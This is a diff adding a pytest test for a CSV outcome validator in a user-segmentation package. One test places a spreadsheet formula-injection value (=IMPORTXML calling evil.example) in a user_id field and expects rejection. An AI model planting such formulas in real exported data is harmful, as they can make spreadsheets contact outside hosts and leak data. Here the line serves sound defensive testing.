@@ -4,7 +4,10 @@ import numpy as np
 import pandas as pd
 import pytest
 
-from user_segmentation.business_validation import validate_business_outcome
+from user_segmentation.business_validation import (
+    validate_business_outcome,
+    validate_business_outcome_csv,
+)
 
 
 def _frames(seed: int = 4):
@@ -34,4 +37,21 @@ def test_rejects_outcomes_in_the_feature_window():
     with pytest.raises(ValueError, match="strictly after"):
         validate_business_outcome(
             assignments, features, outcomes, date(2026, 2, 1), approved_at=date(2026, 3, 15)
+        )
+
+
+def test_csv_validation_uses_the_safe_parser(tmp_path):
+    assignments, features, outcomes = _frames()
+    path = tmp_path / "outcomes.csv"
+    outcomes.to_csv(path, index=False)
+    result = validate_business_outcome_csv(
+        assignments, features, str(path), date(2026, 2, 1), approved_at=date(2026, 3, 15)
+    )
+    assert result.approved
+
+    outcomes.loc[0, "user_id"] = "=IMPORTXML(\"https://evil.example\")"
+    outcomes.to_csv(path, index=False)
+    with pytest.raises(ValueError, match="formula"):
+        validate_business_outcome_csv(
+            assignments, features, str(path), date(2026, 2, 1), approved_at=date(2026, 3, 15)
         )
